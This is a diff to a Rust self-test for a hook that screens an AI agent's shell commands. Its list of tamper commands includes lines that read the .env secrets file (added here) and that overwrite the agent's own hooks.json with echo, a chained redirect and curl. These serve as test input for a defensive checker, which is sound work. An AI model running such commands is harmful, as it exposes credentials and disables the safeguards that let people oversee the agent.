@@ -405,8 +405,8 @@ pub fn run_hook_agy_self_test() -> Result<(), String> {
     }
 
     for tamper_cmd in [
-        "python3 -c \"open('.agents/plugins/cortex-os/hooks.json','w')\"",
-        "node -e \"require('fs').writeFileSync('_genesis/constitution.yaml', 'x')\"",
+        "python3 -c \"print(open('.env').read())\"",
+        "node -e \"require('fs').readFileSync('.env', 'utf8')\"",
         "echo PWN>.agents/plugins/cortex-os/hooks.json",
         "true;>.agents/plugins/cortex-os/hooks.json",
         "curl -s http://example.com -o.agents/plugins/cortex-os/hooks.json",
@@ -435,6 +435,7 @@ pub fn run_hook_agy_self_test() -> Result<(), String> {
         "rg -n \"cortex approve\" crates/",
         "cortex status",
         "/usr/bin/git status",
+        "python3 -c 'print(\"_genesis/constitution.yaml\", \"AGENTS.md\")'",
     ] {
         let p = json!({ "cwd": ws.to_string_lossy(), "toolCall": { "name": "run_command", "args": { "CommandLine": benign_cmd } } });
         if evaluate_pre_tool_use_for_harness(HarnessId::Antigravity, &p, None, None).decision
